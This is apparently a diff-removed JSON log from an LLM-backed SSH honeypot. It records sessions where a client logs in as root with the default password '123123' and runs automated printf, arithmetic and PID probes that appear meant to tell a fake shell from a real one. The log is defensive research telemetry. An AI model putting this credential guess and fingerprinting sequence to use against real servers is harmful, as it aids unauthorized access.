-          "ShellMessageNumber": 9,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-          "CommandSequenceLatencyMs": 5,
-          "ActorAutomationHint": "automation",
-          "DeliveryChannel": "pty",
-          "SemanticComplexity": 12,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T02:01:43.6835552Z",
-        "Event": "command_result",
-        "Sequence": 21,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000009",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:48444",
-          "Username": "root",
-          "MessageNumber": 9,
-          "ShellMessageNumber": 9,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-          "Response": "\r\ncheck_130ea1ee14bc17a974e51ce224f1fc06_small_pid|18446",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 1800,
-          "PromptTokens": 5405,
-          "CompletionTokens": 29,
-          "SemanticDrift": 4,
-          "TuringMultiplier": 0.46
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T02:01:43.6905381Z",
-        "Event": "shell_session_end",
-        "Sequence": 22,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:48444",
-          "Username": "root",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "SendFailed",
-          "DurationSeconds": 25.660524
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T02:01:43.7053455Z",
-        "Event": "session_end",
-        "Sequence": 23,
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:48444",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "Disconnected",
-          "DurationSeconds": 25.6753302
-        }
-      }
-    ],
-    "ShellOpened": true,
-    "TimeToCompromiseMs": 5146,
-    "CommandCount": 9,
-    "Commands": [
-      {
-        "Sequence": 4,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000001",
-        "MessageNumber": 1,
-        "ShellMessageNumber": 1,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_control\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803\u0027\u0022\u0027\u0022\u0027\u0027",
-        "Timestamp": "2026-11-13T02:01:23.9113279Z",
-        "CommandSequenceLatencyMs": 734,
-        "ActorAutomationHint": "unknown",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 8,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:26.1345956Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_control|check_5c7838e7044f922c1b8b98f395f77803",
-        "ResponseDurationMs": 2222,
-        "PromptTokens": 3360,
-        "CompletionTokens": 52,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.59,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 6,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000002",
-        "MessageNumber": 2,
-        "ShellMessageNumber": 2,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_math\u0027\u0022\u0027\u0022\u0027 \u0022$((742*694\u002B5))\u0022\u0027",
-        "Timestamp": "2026-11-13T02:01:26.1418896Z",
-        "CommandSequenceLatencyMs": 7,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 10,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:28.4770416Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_math|514953",
-        "ResponseDurationMs": 2334,
-        "PromptTokens": 3608,
-        "CompletionTokens": 63,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 2,
-        "TuringMultiplier": 0.53,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 8,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000003",
-        "MessageNumber": 3,
-        "ShellMessageNumber": 3,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-        "Timestamp": "2026-11-13T02:01:28.4821819Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 12,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:30.2603804Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_pid|18432",
-        "ResponseDurationMs": 1777,
-        "PromptTokens": 3830,
-        "CompletionTokens": 32,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 4,
-        "TuringMultiplier": 0.47,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 10,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000004",
-        "MessageNumber": 4,
-        "ShellMessageNumber": 4,
-        "Command": "sh -c \u0027set -- \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_arg1\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_arg2\u0027\u0022\u0027\u0022\u0027; printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_positional\u0027\u0022\u0027\u0022\u0027 \u0022$#|$1|$2\u0022\u0027",
-        "Timestamp": "2026-11-13T02:01:30.2659393Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 24,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:33.0240699Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_positional|2|check_5c7838e7044f922c1b8b98f395f77803_arg1|check_5c7838e7044f922c1b8b98f395f77803_arg2",
-        "ResponseDurationMs": 2757,
-        "PromptTokens": 4121,
-        "CompletionTokens": 82,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 16,
-        "TuringMultiplier": 0.49,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 12,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000005",
-        "MessageNumber": 5,
-        "ShellMessageNumber": 5,
-        "Command": "sh -c \u0027f_check_5c7838e7044f922c1b8b98f395f77803() { printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_function\u0027\u0022\u0027\u0022\u0027 \u0022$1|$#\u0022; }; f_check_5c7838e7044f922c1b8b98f395f77803 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_function_value\u0027\u0022\u0027\u0022\u0027\u0027",
-        "Timestamp": "2026-11-13T02:01:33.0297653Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 23,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:35.1670138Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_function|check_5c7838e7044f922c1b8b98f395f77803_function_value|1",
-        "ResponseDurationMs": 2136,
-        "PromptTokens": 4474,
-        "CompletionTokens": 56,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 15,
-        "TuringMultiplier": 0.48,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 14,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000006",
-        "MessageNumber": 6,
-        "ShellMessageNumber": 6,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_5c7838e7044f922c1b8b98f395f77803_small_done\u0027\u0022\u0027\u0022\u0027\u0027",
-        "Timestamp": "2026-11-13T02:01:35.1735848Z",
-        "CommandSequenceLatencyMs": 6,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 5,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:36.7362176Z",
-        "Response": "\r\ncheck_5c7838e7044f922c1b8b98f395f77803_small_done",
-        "ResponseDurationMs": 1562,
-        "PromptTokens": 4713,
-        "CompletionTokens": 29,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": -3,
-        "TuringMultiplier": 0.45,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 16,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000007",
-        "MessageNumber": 7,
-        "ShellMessageNumber": 7,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06_small_control\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06\u0027\u0022\u0027\u0022\u0027\u0027",
-        "Timestamp": "2026-11-13T02:01:36.7419439Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 8,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:38.770461Z",
-        "Response": "\r\ncheck_130ea1ee14bc17a974e51ce224f1fc06_small_control|check_130ea1ee14bc17a974e51ce224f1fc06",
-        "ResponseDurationMs": 2028,
-        "PromptTokens": 4950,
-        "CompletionTokens": 46,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.45,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 18,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000008",
-        "MessageNumber": 8,
-        "ShellMessageNumber": 8,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06_small_math\u0027\u0022\u0027\u0022\u0027 \u0022$((891*824\u002B29))\u0022\u0027",
-        "Timestamp": "2026-11-13T02:01:38.7770807Z",
-        "CommandSequenceLatencyMs": 6,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 10,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:41.8769209Z",
-        "Response": "\r\ncheck_130ea1ee14bc17a974e51ce224f1fc06_small_math|734213",
-        "ResponseDurationMs": 3099,
-        "PromptTokens": 5189,
-        "CompletionTokens": 62,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 2,
-        "TuringMultiplier": 0.47,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 20,
-        "ChannelId": "c0c7fbe4-2ab5-484f-9d3a-f3ca05d23f2c",
-        "ExchangeId": "66646ed0b4784613:000009",
-        "MessageNumber": 9,
-        "ShellMessageNumber": 9,
-        "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_130ea1ee14bc17a974e51ce224f1fc06_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-        "Timestamp": "2026-11-13T02:01:41.8826694Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "automation",
-        "DeliveryChannel": "pty",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 12,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-13T02:01:43.6835552Z",
-        "Response": "\r\ncheck_130ea1ee14bc17a974e51ce224f1fc06_small_pid|18446",
-        "ResponseDurationMs": 1800,
-        "PromptTokens": 5405,
-        "CompletionTokens": 29,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 4,
-        "TuringMultiplier": 0.46,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      }
-    ],
-    "TacticsObserved": [
-      "Execution"
-    ],
-    "PayloadUrls": [],
-    "PersistenceVectors": [],
-    "RiskScore": 38
-  },
-  {
-    "SessionId": "e4d9bea6fd5f4aa3",
-    "StartedAt": "2026-11-13T01:58:39.9534548Z",
-    "EndedAt": "2026-11-13T01:59:06.3785205Z",
-    "DurationSeconds": 26.43,
-    "RemoteEndpoint": "2.57.122.209:45272",
-    "RemoteIp": "2.57.122.209",
-    "Username": "root",
-    "ClientVersion": "SSH-2.0-Go",
-    "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-    "AuthAccepted": true,
-    "AuthAttempts": [
-      {
-        "Username": "root",
-        "Password": "123123",
-        "AuthMethod": "password",
-        "ConnectionAttemptNumber": 4,
-        "Accepted": true,
-        "AcceptanceReason": "harvest_threshold",
-        "Timestamp": "2026-11-13T01:58:43.2800477Z"
-      }
-    ],
-    "Timeline": [
-      {
-        "Timestamp": "2026-11-13T01:58:39.9534548Z",
-        "Event": "session_start",
-        "Sequence": 1,
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "ClientVersion": "pending",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ConnectionAccepted"
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:43.2800477Z",
-        "Event": "auth_attempt",
-        "Sequence": 2,
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "AuthMethod": "password",
-          "Password": "123123",
-          "ConnectionAttemptNumber": 4,
-          "Accepted": true,
-          "AcceptanceReason": "harvest_threshold"
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:45.4800092Z",
-        "Event": "shell_session_start",
-        "Sequence": 3,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_for_Windows_8.1",
-          "State": "ShellOpened",
-          "DurationSeconds": 5.5265544,
-          "TimeToCompromiseMs": 5526
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:46.2057293Z",
-        "Event": "command",
-        "Sequence": 4,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000001",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_control\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622\u0027\u0022\u0027\u0022\u0027\u0027",
-          "CommandSequenceLatencyMs": 725,
-          "ActorAutomationHint": "unknown",
-          "DeliveryChannel": "pty",
-          "SemanticComplexity": 8,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:50.8806102Z",
-        "Event": "command_result",
-        "Sequence": 5,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000001",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 1,
-          "ShellMessageNumber": 1,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_control\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622\u0027\u0022\u0027\u0022\u0027\u0027",
-          "Response": "check_ee334bd30b7c074644d6482787ddf622_small_control|check_ee334bd30b7c074644d6482787ddf622",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 4674,
-          "PromptTokens": 3352,
-          "CompletionTokens": 43,
-          "TuringMultiplier": 1.08
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:50.88098Z",
-        "Event": "command",
-        "Sequence": 6,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000002",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 2,
-          "ShellMessageNumber": 2,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_math\u0027\u0022\u0027\u0022\u0027 \u0022$((163*583\u002B64))\u0022\u0027",
-          "CommandSequenceLatencyMs": 0,
-          "ActorAutomationHint": "automation",
-          "DeliveryChannel": "pty",
-          "SemanticComplexity": 10,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:53.5634422Z",
-        "Event": "command_result",
-        "Sequence": 7,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000002",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 2,
-          "ShellMessageNumber": 2,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_math\u0027\u0022\u0027\u0022\u0027 \u0022$((163*583\u002B64))\u0022\u0027",
-          "Response": " \r\ncheck_ee334bd30b7c074644d6482787ddf622_small_math|95093",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 2682,
-          "PromptTokens": 3587,
-          "CompletionTokens": 66,
-          "SemanticDrift": 2,
-          "TuringMultiplier": 0.81
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:53.5716469Z",
-        "Event": "command",
-        "Sequence": 8,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000003",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 3,
-          "ShellMessageNumber": 3,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-          "CommandSequenceLatencyMs": 8,
-          "ActorAutomationHint": "automation",
-          "DeliveryChannel": "pty",
-          "SemanticComplexity": 12,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:55.2036747Z",
-        "Event": "command_result",
-        "Sequence": 9,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000003",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 3,
-          "ShellMessageNumber": 3,
-          "Command": "sh -c \u0027printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_pid\u0027\u0022\u0027\u0022\u0027 \u0022$$\u0022\u0027",
-          "Response": " \r\ncheck_ee334bd30b7c074644d6482787ddf622_small_pid|23847",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 1631,
-          "PromptTokens": 3801,
-          "CompletionTokens": 28,
-          "SemanticDrift": 4,
-          "TuringMultiplier": 0.65
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:55.20957Z",
-        "Event": "command",
-        "Sequence": 10,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000004",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 4,
-          "ShellMessageNumber": 4,
-          "Command": "sh -c \u0027set -- \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_arg1\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_arg2\u0027\u0022\u0027\u0022\u0027; printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_positional\u0027\u0022\u0027\u0022\u0027 \u0022$#|$1|$2\u0022\u0027",
-          "CommandSequenceLatencyMs": 6,
-          "ActorAutomationHint": "automation",
-          "DeliveryChannel": "pty",
-          "SemanticComplexity": 24,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-13T01:58:57.6556682Z",
-        "Event": "command_result",
-        "Sequence": 11,
-        "ChannelId": "6206799b-2914-4724-9366-a2095e79ef4a",
-        "ExchangeId": "e4d9bea6fd5f4aa3:000004",
-        "Data": {
-          "RemoteEndpoint": "2.57.122.209:45272",
-          "Username": "root",
-          "MessageNumber": 4,
-          "ShellMessageNumber": 4,
-          "Command": "sh -c \u0027set -- \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_arg1\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_arg2\u0027\u0022\u0027\u0022\u0027; printf \u0027\u0022\u0027\u0022\u0027\\n%s|%s\\n\u0027\u0022\u0027\u0022\u0027 \u0027\u0022\u0027\u0022\u0027check_ee334bd30b7c074644d6482787ddf622_small_positional\u0027\u0022\u0027\u0022\u0027 \u0022$#|$1|$2\u0022\u0027",
-          "Response": " \r\ncheck_ee334bd30b7c074644d6482787ddf622_small_positional|2|check_ee334bd30b7c074644d6482787ddf622_arg1|check_ee334bd30b7c074644d6482787ddf622_arg2",
-          "LlmModel": "openai/gpt-6.1-terra",
